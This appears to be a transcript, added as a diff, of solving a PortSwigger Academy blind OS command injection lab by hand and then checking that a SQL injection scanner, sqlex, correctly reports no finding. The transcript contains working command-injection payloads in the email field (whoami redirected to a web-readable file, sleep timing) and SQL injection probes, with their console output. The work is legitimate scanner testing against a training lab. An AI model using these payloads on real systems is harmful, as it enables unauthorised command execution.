@@ -1,0 +1,129 @@
+# LAB-29 transcript — PortSwigger Academy "Blind OS command injection with
+# output redirection".
+#
+# NOT a SQL injection lab. It is in the set as a negative control: a target that
+# is unambiguously exploitable by another class, used to see what sqlex says when
+# the bug in front of it is not the bug it looks for. The lab itself was solved
+# by hand. No code changed and no defect was found.
+#
+# First-hand console output throughout.
+
+# ===========================================================================
+# PART 0 — the target
+# ===========================================================================
+
+$ curl -s -o /dev/null -w "code=%{http_code}\n" https://<lab>/
+code=200
+
+$ curl -s https://<lab>/feedback | grep -oE '<(form|input|textarea)[^>]*>'
+<form id="feedbackForm" action="/feedback/submit" method="POST" enctype="application/x-www-form-urlencoded">
+<input required type="hidden" name="csrf" value="30Vtpy8lp4LdnfplBijVPBS40pBs049k">
+<input required type="text" name="name">
+<input required type="email" name="email">
+<input required type="text" name="subject">
+<textarea required rows="12" cols="300" name="message">
+
+$ curl -s "https://<lab>/product?productId=1" | grep -oE 'src="[^"]*"' | head -3
+src="/resources/labheader/js/labHeader.js"
+src="/resources/images/rating5.png"
+src="/image?filename=19.jpg"
+
+# The image loader is the read-back channel: /image?filename=<name> serves files
+# out of /var/www/images/, which the lab states is writable.
+
+# ===========================================================================
+# PART 1 — the solve, by hand
+# ===========================================================================
+
+$ CSRF=$(curl -s -c jar.txt https://<lab>/feedback | grep -oP 'name="csrf" value="\K[^"]+')
+$ echo "csrf=$CSRF"
+csrf=6vHWUVDszn3r7Met1exXJYdo2X4Hm91s
+
+$ curl -s -o /dev/null -w "submit=%{http_code}\n" -b jar.txt -c jar.txt https://<lab>/feedback/submit \
+    --data-urlencode "csrf=$CSRF" \
+    --data-urlencode "name=tester" \
+    --data-urlencode "email=x||whoami>/var/www/images/sqlex-poc.txt||" \
+    --data-urlencode "subject=hi" \
+    --data-urlencode "message=hi"
+submit=200
+
+$ curl -s -w "\ncode=%{http_code}\n" "https://<lab>/image?filename=sqlex-poc.txt"
+peter-sud6So
+
+code=200
+
+$ curl -s https://<lab>/ | grep -oE "widgetcontainer-lab-status is-[a-z]+|Congratulations, you solved the lab"
+widgetcontainer-lab-status is-solved
+Congratulations, you solved the lab
+
+# ===========================================================================
+# PART 2 — what the endpoint actually does
+# ===========================================================================
+
+# A valid submission answers 200 with a two-byte body; a bad token answers 400.
+# So the sqlex run below (valid session, valid token) was genuinely processed
+# rather than bounced at the token check.
+$ for i in 1 2; do
+    curl -s -o resp$i -w 'code=%{http_code} size=%{size_download}\n' -b jar3.txt \
+      https://<lab>/feedback/submit --data-urlencode "csrf=$CSRF" --data-urlencode "name=t" \
+      --data-urlencode "email=t@x.com" --data-urlencode "subject=s" --data-urlencode "message=m"
+  done
+code=200 size=2
+code=200 size=2
+$ cat resp1
+{}
+$ curl -s -o /dev/null -w 'code=%{http_code} size=%{size_download}\n' -b jar3.txt \
+    https://<lab>/feedback/submit -d "csrf=BAD&name=t&email=t@x.com&subject=s&message=m"
+code=400 size=20
+
+# The token is reusable within the session, which is why one token carried a
+# 483-request scan.
+
+# Timing, three values in the same field:
+$ for e in "t@x.com" "x||sleep 5||" "x' AND 1=(SELECT 1 FROM PG_SLEEP(5))--"; do
+    curl -s -o /dev/null -w 'code=%{http_code} t=%{time_total}\n' -b jar4.txt \
+      https://<lab>/feedback/submit --data-urlencode "csrf=$CSRF" --data-urlencode "name=t" \
+      --data-urlencode "email=$e" --data-urlencode "subject=s" --data-urlencode "message=m"
+  done
+t@x.com                                code=200 t=0.564979
+x||sleep 5||                           code=200 t=5.609310
+x' AND 1=(SELECT 1 FROM PG_SLEEP(5))-- code=500 t=0.577638
+
+# The shell sleeps; the SQL payload breaks the shell command and returns 500
+# immediately. Body of that 500, and of the error-based marker payload:
+$ curl -s -b jar5.txt https://<lab>/feedback/submit --data-urlencode "csrf=$CSRF" \
+    --data-urlencode "name=t" --data-urlencode "email=x' AND 1=(SELECT 1 FROM PG_SLEEP(5))--" \
+    --data-urlencode "subject=s" --data-urlencode "message=m"
+"Could not save"
+$ curl -s -b jar5.txt https://<lab>/feedback/submit --data-urlencode "csrf=$CSRF" \
+    --data-urlencode "name=t" --data-urlencode "email=x' AND 3082 IN (SELECT ('r0oth3x49~1337~END'))--" \
+    --data-urlencode "subject=s" --data-urlencode "message=m"
+"Could not save"
+
+# No DBMS error text, no marker echoed back. A 500 on a quoted payload with a
+# short error body is precisely the shape that a naive "500 == error-based SQLi"
+# rule flags; sqlex requires a DBMS error pattern or the delimited marker
+# (defect 23, LAB-26), so it stays quiet.
+
+# ===========================================================================
+# PART 3 — sqlex against the same parameter
+# ===========================================================================
+
+$ CSRF=$(curl -s -c jar2.txt https://<lab>/feedback | grep -oP 'name="csrf" value="\K[^"]+')
+$ SESS=$(grep -oP 'session\s+\K\S+' jar2.txt)
+$ echo "csrf=$CSRF sess=$SESS"
+csrf=nO2hHdFsTOBKC76LONERNMrBHsWdnZ8j sess=rcTx37PsixaeK1V7Umo0x1U0iXdPLkG6
+
+$ ./sqlex -u "https://<lab>/feedback/submit" \
+          -d "csrf=$CSRF&name=tester&email=test@x.com&subject=hi&message=hi" \
+          --cookie "session=$SESS" -b --flush-session --threads 1 --test-parameter email
+
+[INFO] testing 'POST' parameter 'email'
+[WARNING] parameter 'email' does not appear to be injectable
+
+[CRITICAL] no injectable parameters found
+
+[STATS] 483 requests in 347.0s
+
+# The correct answer. The endpoint is exploitable — just not by this tool's
+# class — and nothing in 483 requests was reported as a finding or a hedge.
